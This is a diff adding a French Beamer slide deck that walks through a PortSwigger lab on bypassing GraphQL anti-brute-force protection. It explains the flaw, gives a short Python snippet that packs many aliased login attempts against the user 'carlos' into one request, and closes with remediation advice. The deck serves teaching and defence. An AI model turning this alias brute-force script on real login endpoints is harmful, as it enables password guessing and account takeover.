@@ -1,0 +1,109 @@
+\documentclass[aspectratio=169]{beamer}
+
+% ======================== PACKAGES ========================
+\usepackage[utf8]{inputenc}
+\usepackage[T1]{fontenc}
+\usepackage[french]{babel}
+\usepackage{listings}
+\usepackage{xcolor}
+
+% ======================== THEME ========================
+\usetheme{Madrid}
+\usecolortheme{seahorse}
+
+% ======================== CODE STYLE ========================
+\lstset{
+    basicstyle=\ttfamily\footnotesize,
+    keywordstyle=\color{blue},
+    stringstyle=\color{red!70!black},
+    commentstyle=\color{green!50!black},
+    breaklines=true,
+    frame=single,
+    showstringspaces=false
+}
+
+% ======================== TITLE ========================
+\title[GraphQL Brute Force]{Contournement des protections anti-brute force en GraphQL}
+\subtitle{Lab PortSwigger -- API Testing}
+\author{Nathan Le Sausse}
+\institute{Unical -- Cybersécurité}
+\date{\today}
+
+% ======================== DOCUMENT ========================
+\begin{document}
+
+\begin{frame}
+    \titlepage
+\end{frame}
+
+\begin{frame}{Plan}
+    \tableofcontents
+\end{frame}
+
+% ------------------------------------------------------------
+\section{Contexte}
+
+\begin{frame}{Contexte}
+    \begin{itemize}
+        \item Lab PortSwigger : \emph{Bypassing GraphQL brute force protections}.
+        \item Objectif : se connecter au compte de \texttt{carlos} malgré une protection anti-brute force.
+        \item Idée clé : GraphQL permet de regrouper \textbf{plusieurs tentatives dans une seule requête} grâce aux \emph{aliases}.
+    \end{itemize}
+\end{frame}
+
+% ------------------------------------------------------------
+\section{Vulnérabilité}
+
+\begin{frame}{La vulnérabilité}
+    \begin{itemize}
+        \item La protection compte les \textbf{requêtes}, pas les tentatives de login.
+        \item En GraphQL, on peut appeler la même mutation $N$ fois dans une requête via des alias :
+    \end{itemize}
+    \begin{block}{Aliases GraphQL}
+        \texttt{bruteforce0: login(...)}\\
+        \texttt{bruteforce1: login(...)}\\
+        \texttt{\dots}
+    \end{block}
+    \begin{itemize}
+        \item Résultat : une centaine de mots de passe testés en \textbf{une seule requête}.
+    \end{itemize}
+\end{frame}
+
+% ------------------------------------------------------------
+\section{Exploitation}
+
+\begin{frame}[fragile]{Le script d'exploitation}
+    \begin{lstlisting}[language=Python]
+query = "mutation login{"
+for i in range(len(passwords)):
+    query += f"""
+      bruteforce{i}:login(input: {{username: "{username}",
+                                    password: "{passwords[i]}"}})
+      {{ token success }}
+    """
+query += "}"
+    \end{lstlisting}
+\end{frame}
+
+\begin{frame}{Résultat}
+    \begin{itemize}
+        \item Chaque alias renvoie un champ \texttt{success}.
+        \item On repère le mot de passe pour lequel \texttt{success == true}.
+        \item Connexion réussie au compte de \texttt{carlos}. \textbf{Lab résolu.}
+    \end{itemize}
+\end{frame}
+
+% ------------------------------------------------------------
+\section{Conclusion}
+
+\begin{frame}{Conclusion}
+    \begin{itemize}
+        \item GraphQL élargit la surface d'attaque : une requête = plusieurs opérations.
+        \item \textbf{Remédiation} : limiter le nombre d'alias/opérations par requête, compter les tentatives applicatives et non les requêtes HTTP.
+    \end{itemize}
+    \vfill
+    \centering
+    \Large Merci de votre attention !
+\end{frame}
+
+\end{document}
